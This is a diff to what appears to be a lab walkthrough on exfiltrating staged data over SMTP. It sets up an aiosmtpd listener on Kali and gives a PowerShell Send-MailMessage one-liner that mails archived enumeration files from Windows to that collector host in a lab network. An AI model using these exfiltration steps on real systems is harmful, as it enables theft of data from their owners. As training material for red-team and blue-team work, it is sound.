@@ -333,7 +333,17 @@ Attackers can use STMP as a vehicle to exfiltrate data that has been previously 
 
 Install and start SMTP server on kali:
 ```
+# installing
 sudo apt install python3-aiosmtpd -y
+
+# This command will appear to hang and won't output anything, leave the terminal window open and running and use a different instance
+sudo python3 -m aiosmtpd -n -l 0.0.0.0:25 > /tmp/smtp_capture.txt
+```
+
+
+From Windows, run this one liner to send the email:
+```
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\enum_stage1.7z","C:\temp\enum_stage2.tar.gz","C:\temp\enum_stage3.zip","C:\temp\enum_stage4.cab" -SmtpServer 10.0.17.37 -Port 25
 ```
 
 Using cat to insert text into a file, run this command below for the receiver script
@@ -375,15 +385,13 @@ print(f"Done. Extracted {saved} attachments.")
 EOF
 ```
 
-Then run the script
+Then run the script in sudo to make sure access to paths is granted
 ```
-python3 /tmp/extract_smtp.py
+sudo python3 /tmp/extract_smtp.py
 ```
 
-From Windows, run this one liner:
-```
-Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\enum_stage1.7z","C:\temp\enum_stage2.tar.gz","C:\temp\enum_stage3.zip","C:\temp\enum_stage4.cab" -SmtpServer 10.0.17.37 -Port 25
-```
+<img width="582" height="200" alt="image" src="https://github.com/user-attachments/assets/41c14dfc-b5a1-4aa4-91c9-475c51392158" />
+
 
 [Video Demo](url)
 
